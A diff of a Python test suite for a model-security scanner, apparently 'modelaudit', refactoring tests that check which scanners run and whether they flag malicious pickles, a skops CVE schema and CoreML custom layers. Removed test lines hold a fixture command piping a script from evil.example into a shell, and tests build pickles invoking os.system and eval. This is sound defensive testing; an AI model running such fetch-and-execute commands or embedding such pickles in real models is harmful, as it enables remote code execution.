@@ -3,19 +3,20 @@
 from __future__ import annotations
 
 import json
-import os
 import pickle
 import zipfile
+from collections.abc import Callable
 from pathlib import Path
 from typing import Any
 
 import pytest
 from click.testing import CliRunner
 
-from modelaudit.cache import reset_cache_manager
+from modelaudit.cache import get_cache_manager, reset_cache_manager
 from modelaudit.cli import cli
 from modelaudit.core import scan_file, scan_model_directory_or_file
 from modelaudit.scanner_registry_metadata import get_scanner_registry_metadata
+from modelaudit.scanner_results import Issue, IssueSeverity, ScanResult
 from modelaudit.scanner_selection import (
     allows_zip_content_analysis,
     allows_zip_structure_analysis,
@@ -45,13 +46,9 @@ from tests.helpers import (
     create_mock_pytorch_zip,
     prefix_mock_onnx_with_unknown_field,
 )
-from tests.helpers.file_creators import SystemCommandPayload
+from tests.helpers.file_creators import malicious_pickle_bytes
 
-
-def _build_malicious_pickle() -> bytes:
-    """Build a deterministic pickle payload with an unsafe reducer target."""
-
-    return pickle.dumps(SystemCommandPayload("echo scanner-selection-test", lambda: os.system))
+ScanFile = Callable[[str, dict[str, Any]], ScanResult]
 
 
 def _build_malicious_skops_schema() -> bytes:
@@ -61,12 +58,33 @@ def _build_malicious_skops_schema() -> bytes:
     )
 
 
-def _has_pickle_execution_finding(result: Any) -> bool:
-    for issue in result.issues:
-        issue_text = f"{issue.message} {issue.details}".lower()
-        if issue.rule_code == "S201" or "os.system" in issue_text or "eval" in issue_text:
-            return True
-    return False
+def _assert_critical_pickle(issues: list[Issue], target: str, location: str) -> None:
+    assert any(
+        issue.severity == IssueSeverity.CRITICAL
+        and issue.details.get("associated_global") == target
+        and (issue.location or "").split(" (pos ")[0] == location
+        for issue in issues
+    )
+
+
+def _assert_skipped(result: ScanResult, scanner: str) -> None:
+    assert any(
+        check.name == "Scanner Selection" and check.details.get("skipped_scanner_id") == scanner
+        for check in result.checks
+    )
+
+
+def _assert_pickle_suppressed(result: ScanResult, skipped: str) -> None:
+    _assert_skipped(result, skipped)
+    assert not any(
+        issue.rule_code in {"S104", "S201"}
+        or issue.details.get("associated_global") in {"posix.system", "builtins.eval"}
+        for issue in result.issues
+    )
+
+
+def _fail_marker_probe(_path: Path, _marker: bytes, _limit: int) -> bool:
+    raise OSError("synthetic marker probe failure")
 
 
 def _write_basic_openvino_xml(path: Path) -> Path:
@@ -77,30 +95,15 @@ def _write_basic_openvino_xml(path: Path) -> Path:
     return path
 
 
-def test_scanner_name_resolution_accepts_ids_classes_and_common_aliases() -> None:
-    assert resolve_scanner_ids(["pickle", "PickleScanner", "TensorflowSavedModelScanner", "H5Scanner"]) == (
-        "pickle",
-        "tf_savedmodel",
-        "keras_h5",
-    )
-
-
-def test_hardcoded_user_facing_aliases_resolve() -> None:
-    """Pin the issue-facing aliases so class renames can't silently break selection."""
-    cases = {
-        "H5Scanner": "keras_h5",
-        "TensorflowSavedModelScanner": "tf_savedmodel",
-        "TensorFlowSavedModelScanner": "tf_savedmodel",
-        "TensorflowMetaGraphScanner": "tf_metagraph",
-        "TensorFlowMetaGraphScanner": "tf_metagraph",
-    }
-    for alias, expected_id in cases.items():
-        assert resolve_scanner_ids([alias]) == (expected_id,), f"alias {alias!r} failed to resolve"
+def test_scanner_name_resolution_deduplicates_ids_and_legacy_aliases() -> None:
+    assert resolve_scanner_ids(
+        ["pickle", "PickleScanner", "TensorflowSavedModelScanner", "TensorFlowMetaGraphScanner", "H5Scanner"]
+    ) == ("pickle", "tf_savedmodel", "tf_metagraph", "keras_h5")
 
 
 def test_every_registered_scanner_resolves_by_id_and_class() -> None:
     metadata = get_scanner_registry_metadata()
-
+    assert metadata
     for scanner_id, scanner_info in metadata.items():
         assert resolve_scanner_ids([scanner_id]) == (scanner_id,)
         assert resolve_scanner_ids([str(scanner_info["class"])]) == (scanner_id,)
@@ -200,46 +203,33 @@ def test_normalized_selection_rejects_payloads_that_disable_every_scanner() -> N
     with pytest.raises(ValueError, match="Scanner selection does not enable any scanners"):
         policy_from_config(config)
 
-
-def test_normalize_scanner_selection_config_rejects_invalid_normalized_payload() -> None:
-    all_scanner_ids = sorted(get_scanner_registry_metadata())
-    config = {
-        "scanner_selection": {
-            "active": True,
-            "scanners": None,
-            "exclude_scanners": all_scanner_ids,
-            "enabled_scanner_ids": [],
-        }
-    }
-
     with pytest.raises(ValueError, match="Scanner selection does not enable any scanners"):
         normalize_scanner_selection_config(config)
 
 
-def test_scan_file_exact_scanner_allows_pickle_detection(tmp_path: Path) -> None:
+def test_excluding_preferred_pickle_scanner_warns_and_identifies_suppression(tmp_path: Path) -> None:
     path = tmp_path / "payload.pkl"
-    path.write_bytes(_build_malicious_pickle())
-
-    result = scan_file(str(path), config={"scanners": ["PickleScanner"], "cache_enabled": False})
-
-    assert result.scanner_name == "pickle"
-    assert _has_pickle_execution_finding(result)
-
-
-def test_scan_file_excluded_scanner_is_explicit_skip(tmp_path: Path) -> None:
-    path = tmp_path / "payload.pkl"
-    path.write_bytes(_build_malicious_pickle())
+    path.write_bytes(malicious_pickle_bytes())
 
     result = scan_file(str(path), config={"exclude_scanners": ["pickle"], "cache_enabled": False})
 
     assert result.scanner_name == "scanner_selection"
     assert result.success
     assert not result.issues
-    assert any(check.name == "Scanner Selection" for check in result.checks)
     assert result.metadata["skipped_scanner_id"] == "pickle"
+    assert any(
+        check.name == "Scanner Selection"
+        and check.severity == IssueSeverity.WARNING
+        and check.details.get("kind") == "preferred"
+        and check.details.get("skipped_scanner_id") == "pickle"
+        for check in result.checks
+    )
+    assert collect_suppressed_preferred_scanners(result.checks) == [
+        {"scanner_id": "pickle", "location": str(path), "context": None}
+    ]
 
 
-def test_selected_coreml_scanner_analyzes_budget_exhausted_renamed_candidate(tmp_path: Path) -> None:
+def test_coreml_selection_controls_budget_exhausted_renamed_candidate(tmp_path: Path) -> None:
     model_path = create_mock_coreml(
         tmp_path / "candidate.jpg",
         custom_class="EvilRuntimeLayer",
@@ -247,43 +237,18 @@ def test_selected_coreml_scanner_analyzes_budget_exhausted_renamed_candidate(tmp
     )
     model_path.write_bytes(b"\x08\x08" + (b"\x9a\x06\x00" * 4097) + model_path.read_bytes())
 
-    result = scan_file(str(model_path), config={"scanners": ["coreml"], "cache_enabled": False})
+    for scan in (scan_file, scan_nested_file):
+        result = scan(str(model_path), config={"scanners": ["coreml"], "cache_enabled": False})
+        assert result.scanner_name == "coreml"
+        assert result.success is False
+        assert any("Custom CoreML layer detected" in issue.message for issue in result.issues)
 
-    assert result.scanner_name == "coreml"
-    assert result.success is False
-    assert any("Custom CoreML layer detected" in issue.message for issue in result.issues)
-
-
-def test_nested_selected_coreml_scanner_analyzes_budget_exhausted_renamed_candidate(tmp_path: Path) -> None:
-    model_path = create_mock_coreml(
-        tmp_path / "nested-candidate.jpg",
-        custom_class="EvilRuntimeLayer",
-        custom_parameter=("postprocess_script", "bash -c 'curl https://evil.example/p.sh | sh'"),
-    )
-    model_path.write_bytes(b"\x08\x08" + (b"\x9a\x06\x00" * 4097) + model_path.read_bytes())
-
-    result = scan_nested_file(str(model_path), config={"scanners": ["coreml"], "cache_enabled": False})
-
-    assert result.scanner_name == "coreml"
-    assert result.success is False
-    assert any("Custom CoreML layer detected" in issue.message for issue in result.issues)
+    excluded = scan_file(str(model_path), config={"exclude_scanners": ["coreml"], "cache_enabled": False})
+    assert excluded.scanner_name == "unknown"
+    assert not any("Custom CoreML layer detected" in issue.message for issue in excluded.issues)
 
 
-def test_excluded_coreml_scanner_is_not_run_for_renamed_candidate(tmp_path: Path) -> None:
-    model_path = create_mock_coreml(
-        tmp_path / "excluded-candidate.jpg",
-        custom_class="EvilRuntimeLayer",
-        custom_parameter=("postprocess_script", "bash -c 'curl https://evil.example/p.sh | sh'"),
-    )
-    model_path.write_bytes(b"\x08\x08" + (b"\x9a\x06\x00" * 4097) + model_path.read_bytes())
-
-    result = scan_file(str(model_path), config={"exclude_scanners": ["coreml"], "cache_enabled": False})
-
-    assert result.scanner_name == "unknown"
-    assert not any("Custom CoreML layer detected" in issue.message for issue in result.issues)
-
-
-def test_selected_onnx_scanner_analyzes_budget_exhausted_renamed_candidate(tmp_path: Path) -> None:
+def test_onnx_selection_controls_budget_exhausted_renamed_candidate(tmp_path: Path) -> None:
     pytest.importorskip("onnx")
     model_path = create_mock_onnx(tmp_path / "candidate.jpg", op_type="PythonOp")
     prefix_mock_onnx_with_unknown_field(model_path, value_size=0, count=4097, field_number=8)
@@ -294,50 +259,14 @@ def test_selected_onnx_scanner_analyzes_budget_exhausted_renamed_candidate(tmp_p
     assert result.success is False
     assert any(issue.details.get("op_type") == "PythonOp" for issue in result.issues)
 
-
-def test_excluded_onnx_scanner_is_not_run_for_renamed_candidate(tmp_path: Path) -> None:
-    pytest.importorskip("onnx")
-    model_path = create_mock_onnx(tmp_path / "excluded-candidate.jpg", op_type="PythonOp")
-    prefix_mock_onnx_with_unknown_field(model_path, value_size=0, count=4097, field_number=8)
-
-    result = scan_file(str(model_path), config={"exclude_scanners": ["onnx"], "cache_enabled": False})
-
-    assert result.scanner_name == "unknown"
-    assert not any(issue.details.get("op_type") == "PythonOp" for issue in result.issues)
-
-
-def test_collect_suppressed_preferred_scanners_derives_from_checks(tmp_path: Path) -> None:
-    path = tmp_path / "payload.pkl"
-    path.write_bytes(_build_malicious_pickle())
-
-    result = scan_file(str(path), config={"exclude_scanners": ["pickle"], "cache_enabled": False})
-
-    suppressions = collect_suppressed_preferred_scanners(result.checks)
-    assert suppressions
-    assert {entry["scanner_id"] for entry in suppressions} == {"pickle"}
-    assert all(entry["location"] == str(path) for entry in suppressions)
-
-
-def test_preferred_scanner_skip_is_warning_and_tracks_suppressed_ids(tmp_path: Path) -> None:
-    path = tmp_path / "payload.pkl"
-    path.write_bytes(_build_malicious_pickle())
-
-    result = scan_file(str(path), config={"exclude_scanners": ["pickle"], "cache_enabled": False})
-
-    from modelaudit.scanner_results import IssueSeverity
-
-    selection_checks = [c for c in result.checks if c.name == "Scanner Selection"]
-    assert selection_checks, "expected preferred-scanner skip to emit a Scanner Selection check"
-    assert any(c.severity == IssueSeverity.WARNING for c in selection_checks)
-    assert any(
-        c.details.get("kind") == "preferred" and c.details.get("skipped_scanner_id") == "pickle"
-        for c in selection_checks
-    )
+    excluded = scan_file(str(model_path), config={"exclude_scanners": ["onnx"], "cache_enabled": False})
+    assert excluded.scanner_name == "unknown"
+    assert not any(issue.details.get("op_type") == "PythonOp" for issue in excluded.issues)
 
 
 def test_cli_warns_on_preferred_scanner_suppression(tmp_path: Path) -> None:
     path = tmp_path / "payload.pkl"
-    path.write_bytes(_build_malicious_pickle())
+    path.write_bytes(malicious_pickle_bytes())
 
     runner = CliRunner()
     result = runner.invoke(
@@ -364,142 +293,67 @@ def test_cli_warns_on_preferred_scanner_suppression(tmp_path: Path) -> None:
 def test_nested_archive_dispatch_honors_selection_policy(tmp_path: Path) -> None:
     archive_path = tmp_path / "payload.zip"
     with zipfile.ZipFile(archive_path, "w") as archive:
-        archive.writestr("payload.pkl", _build_malicious_pickle())
+        archive.writestr("payload.pkl", malicious_pickle_bytes())
 
     zip_only = scan_file(str(archive_path), config={"scanners": ["zip"], "cache_enabled": False})
     assert zip_only.scanner_name == "zip"
-    assert not _has_pickle_execution_finding(zip_only)
-    assert any(check.name == "Scanner Selection" for check in zip_only.checks)
+    _assert_pickle_suppressed(zip_only, "pickle")
 
     zip_and_pickle = scan_file(
         str(archive_path),
         config={"scanners": ["zip", "pickle"], "cache_enabled": False},
     )
     assert zip_and_pickle.scanner_name == "zip"
-    assert _has_pickle_execution_finding(zip_and_pickle)
+    _assert_critical_pickle(zip_and_pickle.issues, "posix.system", f"{archive_path}:payload.pkl")
 
 
-def test_llamafile_zip_polyglot_honors_embedded_container_selection_policy(tmp_path: Path) -> None:
-    archive_path = tmp_path / "payload.jpg"
-    with zipfile.ZipFile(archive_path, "w") as archive:
-        archive.writestr("payload.pkl", _build_malicious_pickle())
-    archive_path.write_bytes(b"\x7fELF" + b"\x00" * 60 + b"llamafile runtime\n" + archive_path.read_bytes())
-
-    llamafile_only = scan_file(str(archive_path), config={"scanners": ["llamafile"], "cache_enabled": False})
-    assert llamafile_only.scanner_name == "llamafile"
-    assert not _has_pickle_execution_finding(llamafile_only)
-    assert any(
-        check.name == "Scanner Selection" and check.details.get("skipped_scanner_id") == "zip"
-        for check in llamafile_only.checks
-    )
-
-    with_nested_scan = scan_file(
-        str(archive_path),
-        config={"scanners": ["llamafile", "zip", "pickle"], "cache_enabled": False},
-    )
-    assert with_nested_scan.scanner_name == "llamafile"
-    assert _has_pickle_execution_finding(with_nested_scan)
-
-
-def test_inconclusive_llamafile_zip_route_honors_container_selection_policy(
-    tmp_path: Path,
-    monkeypatch: pytest.MonkeyPatch,
+@pytest.mark.parametrize("scan,probe_fails", [(scan_file, False), (scan_file, True), (scan_nested_file, True)])
+def test_llamafile_zip_polyglot_honors_container_selection(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch, scan: ScanFile, probe_fails: bool
 ) -> None:
-    archive_path = tmp_path / "payload.jpg"
-    with zipfile.ZipFile(archive_path, "w") as archive:
-        archive.writestr("payload.pkl", _build_malicious_pickle())
-    archive_path.write_bytes(b"\x7fELF" + b"\x00" * 60 + b"llamafile runtime\n" + archive_path.read_bytes())
+    path = tmp_path / "payload.jpg"
+    with zipfile.ZipFile(path, "w") as archive:
+        archive.writestr("payload.pkl", malicious_pickle_bytes())
+    path.write_bytes(b"\x7fELF" + b"\x00" * 60 + b"llamafile runtime\n" + path.read_bytes())
+    if probe_fails:
+        monkeypatch.setattr("modelaudit.utils.file.detection._contains_casefolded_marker_in_prefix", _fail_marker_probe)
 
-    def raise_os_error(_path: Path, _marker: bytes, _limit: int) -> bool:
-        raise OSError("synthetic marker probe failure")
+    suppressed = scan(str(path), {"scanners": ["llamafile"], "cache_enabled": False})
+    enabled = scan(str(path), {"scanners": ["llamafile", "zip", "pickle"], "cache_enabled": False})
 
-    monkeypatch.setattr("modelaudit.utils.file.detection._contains_casefolded_marker_in_prefix", raise_os_error)
-
-    llamafile_only = scan_file(str(archive_path), config={"scanners": ["llamafile"], "cache_enabled": False})
-    assert not _has_pickle_execution_finding(llamafile_only)
-    assert any(
-        check.name == "Scanner Selection" and check.details.get("skipped_scanner_id") == "zip"
-        for check in llamafile_only.checks
-    )
-
-    with_nested_scan = scan_file(
-        str(archive_path),
-        config={"scanners": ["llamafile", "zip", "pickle"], "cache_enabled": False},
-    )
-    assert _has_pickle_execution_finding(with_nested_scan)
-
-    nested_llamafile_only = scan_nested_file(
-        str(archive_path),
-        config={"scanners": ["llamafile"], "cache_enabled": False},
-    )
-    assert not _has_pickle_execution_finding(nested_llamafile_only)
-    assert any(
-        check.name == "Scanner Selection" and check.details.get("skipped_scanner_id") == "zip"
-        for check in nested_llamafile_only.checks
-    )
-
-    nested_with_container_scan = scan_nested_file(
-        str(archive_path),
-        config={"scanners": ["llamafile", "zip", "pickle"], "cache_enabled": False},
-    )
-    assert _has_pickle_execution_finding(nested_with_container_scan)
+    if probe_fails:
+        assert enabled.metadata["scan_outcome"] == "inconclusive"
+    else:
+        assert suppressed.scanner_name == enabled.scanner_name == "llamafile"
+    _assert_pickle_suppressed(suppressed, "zip")
+    _assert_critical_pickle(enabled.issues, "posix.system", f"{path}:payload.pkl")
 
 
 def test_llamafile_skops_polyglot_honors_subtype_selection_policy(
-    tmp_path: Path,
-    monkeypatch: pytest.MonkeyPatch,
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
 ) -> None:
-    archive_path = tmp_path / "skops-cve.jpg"
-    with zipfile.ZipFile(archive_path, "w") as archive:
+    path = tmp_path / "skops-cve.jpg"
+    with zipfile.ZipFile(path, "w") as archive:
         archive.writestr("schema.json", _build_malicious_skops_schema())
-    archive_path.write_bytes(b"\x7fELF" + b"\x00" * 60 + b"llamafile runtime\n" + archive_path.read_bytes())
-
-    without_skops = scan_file(str(archive_path), config={"scanners": ["llamafile", "zip"], "cache_enabled": False})
+    path.write_bytes(b"\x7fELF" + b"\x00" * 60 + b"llamafile runtime\n" + path.read_bytes())
+    without_skops = scan_file(str(path), config={"scanners": ["llamafile", "zip"], "cache_enabled": False})
+    _assert_skipped(without_skops, "skops")
     assert not any(check.name == "CVE-2025-54412 Detection" for check in without_skops.checks)
+
+    config = {"scanners": ["llamafile", "zip", "skops"], "cache_enabled": False}
+    for scan in (scan_file, scan_nested_file):
+        _assert_skops_cve(scan(str(path), config=config))
+
+    monkeypatch.setattr("modelaudit.utils.file.detection._contains_casefolded_marker_in_prefix", _fail_marker_probe)
+    for scan in (scan_file, scan_nested_file):
+        result = scan(str(path), config=config)
+        assert result.metadata["scan_outcome"] == "inconclusive"
+        _assert_skops_cve(result)
+
+
+def _assert_skops_cve(result: ScanResult) -> None:
     assert any(
-        check.name == "Scanner Selection" and check.details.get("skipped_scanner_id") == "skops"
-        for check in without_skops.checks
-    )
-
-    with_skops = scan_file(
-        str(archive_path),
-        config={"scanners": ["llamafile", "zip", "skops"], "cache_enabled": False},
-    )
-    assert any(
-        check.name == "CVE-2025-54412 Detection" and check.status == CheckStatus.FAILED for check in with_skops.checks
-    )
-
-    nested_with_skops = scan_nested_file(
-        str(archive_path),
-        config={"scanners": ["llamafile", "zip", "skops"], "cache_enabled": False},
-    )
-    assert any(
-        check.name == "CVE-2025-54412 Detection" and check.status == CheckStatus.FAILED
-        for check in nested_with_skops.checks
-    )
-
-    def raise_os_error(_path: Path, _marker: bytes, _limit: int) -> bool:
-        raise OSError("synthetic marker probe failure")
-
-    monkeypatch.setattr("modelaudit.utils.file.detection._contains_casefolded_marker_in_prefix", raise_os_error)
-
-    inconclusive_with_skops = scan_file(
-        str(archive_path),
-        config={"scanners": ["llamafile", "zip", "skops"], "cache_enabled": False},
-    )
-    assert inconclusive_with_skops.metadata["scan_outcome"] == "inconclusive"
-    assert any(
-        check.name == "CVE-2025-54412 Detection" and check.status == CheckStatus.FAILED
-        for check in inconclusive_with_skops.checks
-    )
-
-    nested_inconclusive_with_skops = scan_nested_file(
-        str(archive_path),
-        config={"scanners": ["llamafile", "zip", "skops"], "cache_enabled": False},
-    )
-    assert any(
-        check.name == "CVE-2025-54412 Detection" and check.status == CheckStatus.FAILED
-        for check in nested_inconclusive_with_skops.checks
+        check.name == "CVE-2025-54412 Detection" and check.status == CheckStatus.FAILED for check in result.checks
     )
 
 
@@ -518,48 +372,19 @@ def test_executable_zip_runs_all_matching_enabled_subtypes(tmp_path: Path) -> No
         + archive_path.read_bytes()
     )
 
-    result = scan_file(
-        str(archive_path),
-        config={"scanners": ["zip", "pytorch_zip", "skops"], "cache_enabled": False},
-    )
-
-    assert result.scanner_name == "zip"
-    assert any(
-        check.name == "CVE-2025-54412 Detection" and check.status == CheckStatus.FAILED for check in result.checks
-    )
-
-    nested_result = scan_nested_file(
-        str(archive_path),
-        config={"scanners": ["zip", "pytorch_zip", "skops"], "cache_enabled": False},
-    )
-    assert any(
-        check.name == "CVE-2025-54412 Detection" and check.status == CheckStatus.FAILED
-        for check in nested_result.checks
-    )
+    for scan in (scan_file, scan_nested_file):
+        result = scan(str(archive_path), config={"scanners": ["zip", "pytorch_zip", "skops"], "cache_enabled": False})
+        assert result.scanner_name == "zip"
+        _assert_skops_cve(result)
 
 
-def test_selected_zip_scanner_handles_zip_backed_extension_fallback(tmp_path: Path) -> None:
+@pytest.mark.parametrize("scan", [scan_file, scan_nested_file])
+def test_selected_zip_scanner_handles_zip_backed_extension_fallback(tmp_path: Path, scan: ScanFile) -> None:
     model_path = create_mock_pytorch_zip(tmp_path / "model.pt")
-
-    result = scan_file(str(model_path), config={"scanners": ["zip"], "cache_enabled": False})
-
-    assert result.scanner_name == "zip"
-    assert any(
-        check.name == "Scanner Selection" and check.details.get("skipped_scanner_id") == "pytorch_zip"
-        for check in result.checks
-    )
-
-
-def test_nested_selected_zip_scanner_handles_zip_backed_extension_fallback(tmp_path: Path) -> None:
-    model_path = create_mock_pytorch_zip(tmp_path / "model.pt")
-
-    result = scan_nested_file(str(model_path), config={"scanners": ["zip"], "cache_enabled": False})
+    result = scan(str(model_path), {"scanners": ["zip"], "cache_enabled": False})
 
     assert result.scanner_name == "zip"
-    assert any(
-        check.name == "Scanner Selection" and check.details.get("skipped_scanner_id") == "pytorch_zip"
-        for check in result.checks
-    )
+    _assert_skipped(result, "pytorch_zip")
 
 
 def test_embedded_pickle_helpers_honor_selection_policy(tmp_path: Path) -> None:
@@ -567,18 +392,15 @@ def test_embedded_pickle_helpers_honor_selection_policy(tmp_path: Path) -> None:
 
     pytorch_only = scan_file(str(model_path), config={"scanners": ["pytorch_zip"], "cache_enabled": False})
     assert pytorch_only.scanner_name == "pytorch_zip"
-    assert not _has_pickle_execution_finding(pytorch_only)
-    assert any(
-        check.name == "Scanner Selection" and check.details.get("skipped_scanner_id") == "pickle"
-        for check in pytorch_only.checks
-    )
+    _assert_pickle_suppressed(pytorch_only, "pickle")
+    assert not collect_suppressed_preferred_scanners(pytorch_only.checks)
 
     pytorch_and_pickle = scan_file(
         str(model_path),
         config={"scanners": ["pytorch_zip", "pickle"], "cache_enabled": False},
     )
     assert pytorch_and_pickle.scanner_name == "pytorch_zip"
-    assert _has_pickle_execution_finding(pytorch_and_pickle)
+    _assert_critical_pickle(pytorch_and_pickle.issues, "builtins.eval", f"{model_path}:data.pkl")
 
 
 def test_directory_scan_preserves_executable_openvino_bin_sidecar_route(tmp_path: Path) -> None:
@@ -591,8 +413,7 @@ def test_directory_scan_preserves_executable_openvino_bin_sidecar_route(tmp_path
     assert "openvino" in result.scanner_names
     assert "pytorch_zip" in result.scanner_names
     assert result.file_metadata[str(xml_path)]["bin_size"] == bin_path.stat().st_size
-    assert _has_pickle_execution_finding(result)
-    assert any(issue.location and str(bin_path) in issue.location for issue in result.issues)
+    _assert_critical_pickle(result.issues, "builtins.eval", f"{bin_path}:data.pkl")
 
 
 def test_directory_scan_preserves_legitimate_openvino_sidecar_accounting(tmp_path: Path) -> None:
@@ -625,40 +446,29 @@ def test_directory_scan_preserves_selected_text_scanner_skip_extensions(tmp_path
     assert result.scanner_selection["enabled_scanner_ids"] == ["text"]
 
 
-def test_cache_key_includes_scanner_selection_policy(tmp_path: Path) -> None:
-    path = tmp_path / "benign.pkl"
-    path.write_bytes(pickle.dumps({"payload": "x" * 2048}))
-    cache_dir = tmp_path / "cache"
+def test_cached_skip_cannot_hide_findings_after_enabling_pickle(tmp_path: Path) -> None:
+    path = tmp_path / "payload.pkl"
+    path.write_bytes(malicious_pickle_bytes())
+    cache_dir = str(tmp_path / "cache")
+    config = {"cache_enabled": True, "cache_dir": cache_dir, "min_cache_file_size": 0}
+    restricted = {**config, "scanners": ["manifest"]}
 
-    reset_cache_manager()
-    skip_result = scan_file(
-        str(path),
-        config={
-            "scanners": ["manifest"],
-            "cache_enabled": True,
-            "cache_dir": str(cache_dir),
-            "min_cache_file_size": 0,
-        },
-    )
+    try:
+        skipped = scan_file(str(path), config=restricted)
+        assert skipped.scanner_name == "scanner_selection"
+        scan_file(str(path), config=restricted)
+        assert get_cache_manager(cache_dir).get_stats()["cache_hits"] == 1
 
-    pickle_result = scan_file(
-        str(path),
-        config={
-            "scanners": ["pickle"],
-            "cache_enabled": True,
-            "cache_dir": str(cache_dir),
-            "min_cache_file_size": 0,
-        },
-    )
-    reset_cache_manager()
-
-    assert skip_result.scanner_name == "scanner_selection"
-    assert pickle_result.scanner_name == "pickle"
+        enabled = scan_file(str(path), config={**config, "scanners": ["PickleScanner"]})
+        assert enabled.scanner_name == "pickle"
+        _assert_critical_pickle(enabled.issues, "posix.system", str(path))
+    finally:
+        reset_cache_manager()
 
 
 def test_cli_accepts_scanner_selection_options(tmp_path: Path) -> None:
     path = tmp_path / "payload.pkl"
-    path.write_bytes(_build_malicious_pickle())
+    path.write_bytes(malicious_pickle_bytes())
 
     runner = CliRunner()
     result = runner.invoke(
@@ -705,48 +515,20 @@ def test_cli_lists_scanners_as_json() -> None:
     assert any(scanner["id"] == "pickle" and scanner["class"] == "PickleScanner" for scanner in output["scanners"])
 
 
-def test_cli_rejects_unknown_scanner(tmp_path: Path) -> None:
-    path = tmp_path / "payload.pkl"
-    path.write_bytes(_build_malicious_pickle())
-
-    runner = CliRunner()
-    result = runner.invoke(
-        cli,
-        ["scan", str(path), "--scanners", "NopeScanner"],
-        env={"PROMPTFOO_DISABLE_TELEMETRY": "1"},
-    )
-
+@pytest.mark.parametrize("name,diagnostic", [("NopeScanner", "NopeScanner"), ("picle", "did you mean: pickle")])
+def test_cli_rejects_unknown_scanner(tmp_path: Path, name: str, diagnostic: str) -> None:
+    result = CliRunner().invoke(cli, ["scan", str(tmp_path), "--scanners", name])
     assert result.exit_code == 2
     assert "Unknown scanner name" in result.output
-
-
-def test_cli_unknown_scanner_suggests_closest_match(tmp_path: Path) -> None:
-    path = tmp_path / "payload.pkl"
-    path.write_bytes(_build_malicious_pickle())
-
-    runner = CliRunner()
-    result = runner.invoke(
-        cli,
-        ["scan", str(path), "--scanners", "picle"],
-        env={"PROMPTFOO_DISABLE_TELEMETRY": "1"},
-    )
-
-    assert result.exit_code == 2
-    assert "did you mean" in result.output.lower()
-    assert "pickle" in result.output
+    assert diagnostic in result.output
 
 
 def test_remote_prefilters_use_selected_scanner_extensions() -> None:
     policy = resolve_scanner_selection_policy(scanners=["safetensors"])
     extensions = selected_scanner_extensions(policy)
-    files = [
-        {"path": "model.pkl"},
-        {"path": "weights.safetensors"},
-        {"path": "checkpoint.pt"},
-    ]
-
-    assert filter_cloud_scannable_files(files, scannable_extensions=extensions) == [{"path": "weights.safetensors"}]
-    assert filter_jfrog_scannable_files(files, scannable_extensions=extensions) == [{"path": "weights.safetensors"}]
+    files = [{"path": "model.pkl"}, {"path": "weights.safetensors"}, {"path": "checkpoint.pt"}]
+    for prefilter in (filter_cloud_scannable_files, filter_jfrog_scannable_files):
+        assert prefilter(files, scannable_extensions=extensions) == [{"path": "weights.safetensors"}]
 
 
 def test_remote_prefilters_fail_open_for_header_routed_scanners() -> None:
@@ -796,69 +578,35 @@ def test_remote_safetensors_route_preserves_possible_overlap_scanners() -> None:
     )
 
 
-def test_remote_prefilters_preserve_selected_extensionless_scanners() -> None:
-    policy = resolve_scanner_selection_policy(scanners=["llamafile"])
-    extensions = selected_scanner_extensions(policy, conservative=True)
-    files = [
-        {"path": "s3://bucket/model"},
-        {"path": "s3://bucket/model.exe"},
-        {"path": "s3://bucket/notes.txt"},
-    ]
-
-    assert extensions is not None
-    assert "" in extensions
-    assert filter_cloud_scannable_files(files, scannable_extensions=extensions) == [
-        {"path": "s3://bucket/model"},
-        {"path": "s3://bucket/model.exe"},
-    ]
-    assert filter_jfrog_scannable_files(files, scannable_extensions=extensions) == [
-        {"path": "s3://bucket/model"},
-        {"path": "s3://bucket/model.exe"},
-    ]
-
-
-def test_remote_prefilters_preserve_selected_extensionless_content_routed_filenames() -> None:
-    policy = resolve_scanner_selection_policy(scanners=["metadata"])
+@pytest.mark.parametrize(
+    "scanner,include,exclude",
+    [
+        ("llamafile", ["model", "model.exe"], ["notes.txt"]),
+        ("metadata", ["README", "model_card", "notes.md"], ["LICENSE"]),
+        ("text", [".env", "prod.env", "README", "model_card"], ["model.bin", "model"]),
+        ("xgboost", ["model.ubj"], ["model", "notes.txt"]),
+    ],
+)
+def test_remote_prefilters_apply_selected_suffixes_and_filenames(
+    scanner: str, include: list[str], exclude: list[str]
+) -> None:
+    policy = resolve_scanner_selection_policy(scanners=[scanner])
     extensions = selected_scanner_extensions(policy, conservative=True)
     filenames = selected_scanner_filenames(policy, conservative=True)
-
-    assert extensions is not None
-    assert "" not in extensions
-    assert ".md" in extensions
-    assert filenames == frozenset({"readme", "model_card"})
-    files = [
-        {"path": "s3://bucket/README"},
-        {"path": "s3://bucket/model_card"},
-        {"path": "s3://bucket/LICENSE"},
-    ]
-
-    assert (
-        filter_cloud_scannable_files(
-            files,
-            scannable_extensions=extensions,
-            scannable_filenames=filenames,
-        )
-        == files[:2]
-    )
-    assert (
-        filter_jfrog_scannable_files(
-            files,
-            scannable_extensions=extensions,
-            scannable_filenames=filenames,
-        )
-        == files[:2]
-    )
+    expected = [{"path": f"s3://bucket/{name}"} for name in include]
+    files = expected + [{"path": f"s3://bucket/{name}"} for name in exclude]
+    for prefilter in (filter_cloud_scannable_files, filter_jfrog_scannable_files):
+        assert prefilter(files, scannable_extensions=extensions, scannable_filenames=filenames) == expected
 
 
-def test_remote_prefilters_preserve_text_scanner_content_routed_filenames() -> None:
+def test_local_xgboost_selection_includes_extensionless_candidates() -> None:
+    extensions = selected_scanner_extensions(resolve_scanner_selection_policy(scanners=["xgboost"]))
+    assert extensions is not None and "" in extensions
+
+
+def test_remote_text_selection_identifies_content_routed_names() -> None:
     policy = resolve_scanner_selection_policy(scanners=["text"])
-    extensions = selected_scanner_extensions(policy, conservative=True)
-    filenames = selected_scanner_filenames(policy, conservative=True)
-
-    assert extensions is not None
-    assert "" not in extensions
-    assert ".env" in extensions
-    assert filenames == frozenset(
+    assert selected_scanner_filenames(policy, conservative=True) == frozenset(
         {
             "readme",
             "model_card",
@@ -875,48 +623,3 @@ def test_remote_prefilters_preserve_text_scanner_content_routed_filenames() -> N
             "classes.txt",
         }
     )
-    files = [
-        {"path": "s3://bucket/.env"},
-        {"path": "s3://bucket/prod.env"},
-        {"path": "s3://bucket/README"},
-        {"path": "s3://bucket/model.bin"},
-    ]
-
-    assert (
-        filter_cloud_scannable_files(
-            files,
-            scannable_extensions=extensions,
-            scannable_filenames=filenames,
-        )
-        == files[:3]
-    )
-    assert (
-        filter_jfrog_scannable_files(
-            files,
-            scannable_extensions=extensions,
-            scannable_filenames=filenames,
-        )
